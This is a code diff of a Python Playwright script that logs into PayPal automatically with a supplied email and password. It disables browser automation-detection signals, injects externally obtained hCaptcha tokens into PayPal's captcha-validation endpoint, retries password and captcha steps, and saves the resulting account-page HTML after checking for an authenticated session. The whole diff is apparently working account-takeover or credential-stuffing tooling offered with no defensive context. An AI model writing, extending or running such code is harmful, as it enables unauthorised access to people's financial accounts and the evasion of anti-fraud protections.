@@ -83,6 +83,19 @@ async def send(pg):
         except Exception: pass
         if len(b)>300: return b
 
+async def verlogin(pg):
+    try: await pg.goto('https://www.paypal.com/myaccount/home',wait_until='domcontentloaded',timeout=45000)
+    except Exception as ex: print('vgoto',repr(ex)[:50],flush=True)
+    await pg.wait_for_timeout(4000)
+    try: html=await pg.content()
+    except Exception: html=''
+    open('i31723_myacc.html','w').write(html)
+    low=html.lower()
+    authed = ('login_email' not in low) and bool(re.search(r'log ?out|sign ?out|"home"|overview|logout',low))
+    if 'login_email' in low: authed=False
+    print('VERIFY',len(html),'authed',authed,flush=True)
+    return authed,html
+
 async def run(email,pw,ua):
     async with async_playwright() as p:
         b=await p.chromium.launch(headless=(os.environ.get('HL','0')=='1'),args=['--no-sandbox','--disable-dev-shm-usage','--disable-blink-features=AutomationControlled'])
@@ -95,60 +108,43 @@ async def run(email,pw,ua):
             if form: break
         if not form: print('NOFORM',flush=True); await b.close(); return False
         print('FORM',len(form),flush=True)
-        base=fields(form)
-        if 'login_email' not in base: print('NOEMAILFIELD',list(base)[:6],flush=True)
-        base['login_email']=email
+        base=fields(form); base['login_email']=email
         body='&'.join(k+'='+str(v) for k,v in base.items())
         st,resp=(await pg.evaluate(JS_POST,[U,body,True]))
         print('EMAIL',st,len(resp),flush=True)
-        done_pw=False; solved=0
-        for step in range(6):
+        pwd_done=0; caps=0
+        for step in range(8):
             try: j=json.loads(resp)
             except: j={}
             html=j.get('htmlResponse','') if isinstance(j,dict) else ''
-            txt=(html or str(j)).lower()
-            # logged in?
-            if re.search(r'log ?out|myaccount|welcome back|logged in',txt) and 'challenge' not in txt[:80]:
-                h=await send(pg); open('i31723_myacc.html','w').write(h or '')
-                print('LOGGEDIN',flush=True); await b.close(); return True
-            ispwd = ('login_password' in html) or (j.get('pageQualifier')=='input_password') or ((j.get('profile') or {}).get('email') and j.get('pageQualifier'))
-            iscap = ('hcaptcha' in txt) or ('authchallenge_response' in html) or (j.get('pageQualifier')=='captcha')
-            if ispwd and not done_pw:
+            txt=(html or '').lower()
+            pq=j.get('pageQualifier')
+            ispwd = (pq=='input_password') or ('name="login_password"' in html) or ('id="password"' in html)
+            iscap = ('hcaptcha' in txt) or ('authchallenge_response' in html) or ('authchallenge_response' in str(j))
+            print('STATE',step,'pq',pq,'pwd',ispwd,'cap',iscap,'len',len(resp),flush=True)
+            if ispwd and pwd_done<2:
                 d=dict(base); d['login_password']=pw; d['splitLoginContext']='inputPassword'
                 body2='&'.join(k+'='+str(v) for k,v in d.items())
                 st3,r3=(await pg.evaluate(JS_POST,[U,body2,True]))
-                resp=r3; done_pw=True
-                print('PWD',st3,len(r3),flush=True); open('i31723_pwdresp.txt','w').write(r3)
+                resp=r3; pwd_done+=1; print('PWD',st3,len(r3),flush=True); open('i31723_pwdresp.txt','w').write(r3)
                 continue
             if iscap:
-                src = html if html else str(j)
-                tok=await mint(pg,src)
+                tok=await mint(pg,html if html else str(j))
                 print('TOK',len(tok),flush=True)
-                cf=fields(src)
+                cf=fields(html) if html else {}
                 if tok: cf['authchallenge_response']=tok
-                # extract challenge form fields from source if any
-                body3='&'.join(k+'='+str(v) for k,v in cf.items()) if cf else ''
-                if not body3:
-                    body3='jse='
+                body3='&'.join(k+'='+str(v) for k,v in cf.items())
                 st4,r4=(await pg.evaluate(JS_POST,['https://www.paypal.com/auth/validatecaptcha',body3,True]))
-                resp=r4; solved+=1
-                print('CAPPOST',st4,len(r4),r4[:180].replace(chr(10),' '),flush=True)
+                resp=r4; caps+=1; print('CAPPOST',st4,len(r4),r4[:200].replace(chr(10),' '),flush=True)
                 open('i31723_capresp.txt','w').write(r4)
-                if solved>=2: break
+                if caps>=3: break
                 continue
-            # unknown -> try password then break
-            if not done_pw:
-                d=dict(base); d['login_password']=pw; d['splitLoginContext']='inputPassword'
-                body2='&'.join(k+'='+str(v) for k,v in d.items())
-                st3,r3=(await pg.evaluate(JS_POST,[U,body2,True]))
-                resp=r3; done_pw=True; print('PWD?',st3,len(r3),flush=True)
-                continue
+            # no clear state -> stop loop
+            print('NOSTATE',resp[:120].replace(chr(10),' '),flush=True)
             break
-        # final check
-        try: txt=str(resp).lower()
-        except: txt=''
-        if re.search(r'log ?out|myaccount|welcome back|logged in',txt):
-            h=await send(pg); open('i31723_myacc.html','w').write(h or '')
+        ok,html=await verlogin(pg)
+        if ok:
+            await send(pg)
             await b.close(); return True
         await b.close(); return False
 
